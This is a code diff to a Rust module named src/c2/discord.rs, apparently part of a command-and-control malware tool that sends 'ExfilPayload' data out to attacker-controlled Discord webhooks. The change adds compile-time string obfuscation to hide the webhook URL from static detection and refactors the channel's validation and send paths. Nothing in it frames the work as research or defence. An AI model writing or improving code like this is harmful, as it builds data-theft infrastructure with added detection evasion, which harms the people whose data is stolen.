@@ -1,8 +1,9 @@
 // src/c2/discord.rs
-use std::time::Duration;
+use std::{sync::OnceLock, time::Duration};
 use serde_json::json;
 use zeroize::Zeroize;
 use crate::c2::c2_manager::{Channel, ChannelError, ExfilPayload};
+use rust_code_obfuscator::obfuscate_string;
 
 const TIMEOUT: Duration = Duration::from_secs(10);
 
@@ -32,7 +33,6 @@ fn map_ureq_error(e: ureq::Error) -> ChannelError {
     }
 }
 
-
 fn classify_status(code: u16) -> ChannelError {
     match code {
         401 | 404 => ChannelError::InvalidConfig,
@@ -49,6 +49,19 @@ fn build_agent() -> ureq::Agent {
         .new_agent()
 }
 
+/// Decrypt the webhook prefix at runtime, cache it.
+fn discord_prefix() -> &'static str {
+    static PREFIX: OnceLock<String> = OnceLock::new();
+    PREFIX.get_or_init(|| {
+        obfuscate_string!("https://discord.com/api/webhooks/").to_string()
+    })
+}
+
+/// Single source of truth for the URL check.
+fn is_valid_webhook_url(url: &str) -> bool {
+    url.starts_with(discord_prefix())
+}
+
 pub struct DiscordWebhook {
     pub url: String,
 }
@@ -61,7 +74,7 @@ impl Drop for DiscordWebhook {
 
 impl DiscordWebhook {
     pub fn new(url: String) -> Result<Self, ChannelError> {
-        if !url.starts_with("https://discord.com/api/webhooks/") && !url.starts_with("https://discordapp.com/api/webhooks/"){
+        if !is_valid_webhook_url(&url) {
             return Err(ChannelError::InvalidConfig);
         }
         Ok(DiscordWebhook { url })
@@ -131,14 +144,17 @@ impl Channel for DiscordChannel {
     }
 
     fn validate(&self) -> Result<(), ChannelError> {
-        if !self.url.starts_with("https://discord.com/api/webhooks/") && !self.url.starts_with("https://discordapp.com/api/webhooks/") {
-            return Err(ChannelError::InvalidConfig);
-        }
-        DiscordWebhook::new(self.url.clone())?.validate().map_err(|e| { print_err(e); e })
+        // DiscordWebhook::new already validates the URL via
+        // is_valid_webhook_url — no duplicate check here.
+        DiscordWebhook::new(self.url.clone())
+            .map_err(|e| { print_err(e); e })?
+            .validate()
+            .map_err(|e| { print_err(e); e })
     }
 
     fn send(&self, p: &ExfilPayload) -> Result<(), ChannelError> {
-        let webhook = DiscordWebhook::new(self.url.clone()).map_err(|e| { print_err(e); e })?;
+        let webhook = DiscordWebhook::new(self.url.clone())
+            .map_err(|e| { print_err(e); e })?;
         webhook.send(p).map_err(|e| { print_err(e); e })
     }
 
